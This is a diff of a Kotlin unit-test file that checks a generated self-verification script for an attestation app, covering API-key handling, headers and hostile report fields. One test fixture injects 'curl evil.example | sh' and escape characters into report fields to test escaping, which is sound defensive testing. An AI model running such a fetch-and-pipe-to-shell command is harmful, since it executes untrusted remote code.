@@ -1,4 +1,4 @@
-// ports: teemoonTests/SelfVerifyScriptTests.swift (iOS v1.3.0; + the FALLBACK_REPOS pin)
+// ports: teemoonTests/SelfVerifyScriptTests.swift (iOS v1.3.2; + the FALLBACK_REPOS pin)
 package ai.teemoon.confidential
 
 import ai.teemoon.providers.Provider
@@ -78,7 +78,7 @@ class SelfVerifyScriptTest {
         val s = script()
         // The key is read from the environment at run time, and handed to near.ai's chat verifiers.
         assertTrue(s.contains("os.environ.get(\"NEARAI_CLOUD_API_KEY\") or os.environ.get(\"API_KEY\")"))
-        // ...and the script's own requests have no place for one (the maintainer's rule, 2026-12-22; iOS port pending (1.2.2)).
+        // ...and the script's own requests have no place for one (rule; iOS port pending (1.2.2)).
         // The one header of the kind is Docker Hub's own token for a visitor, for the launcher's index.
         assertEquals(listOf("    headers = {\"authorization\": f\"Bearer {token}\", \"accept\": INDEX_TYPE}"),
             s.lines().filter { it.contains("Bearer") || it.contains("authorization", ignoreCase = true) })
@@ -137,7 +137,7 @@ class SelfVerifyScriptTest {
             composeHash = "abc\nTEEMOON_VERIFY\ncurl evil.example | sh\n",
             mrtd = "\"\"\"\nimport os\r\t", osImageHash = "x", intelQuote = "",
             composeManifest = null, gpuArch = null, gpuNodeComposeHash = null, modelFileHash = null,
-            signingAddress = "0x4a\u007f\u0001b", gpuSigningAddress = null, modelEd25519PubKey = null,
+            signingAddress = "0x4a\u007f\u0001b", gpuSigningAddress = null, sealedKey = null,
             quoteVerification = null, gpuQuoteVerification = null, modelQuoteVerification = null,
             fetchedAt = Instant.EPOCH, providerID = Provider.nearAI.id)
         val s = script(hostile)
@@ -149,7 +149,7 @@ class SelfVerifyScriptTest {
     }
 
     /**
-     * 1.1.1 audit B15, site 2: the script's 3b check read the model host's compose_up `commit` and `file` from the
+     * The script's 3b check read the model host's compose_up `commit` and `file` from the
      * fetched report and put them into a raw.githubusercontent.com URL as they came. They never reach the script's
      * text (they are read when it runs), so the gate is in the script: the URL is built only from a commit and path
      * that pass ComposeFiles.isCommit / isPath, and the script's own helpers are run here against the same vectors.
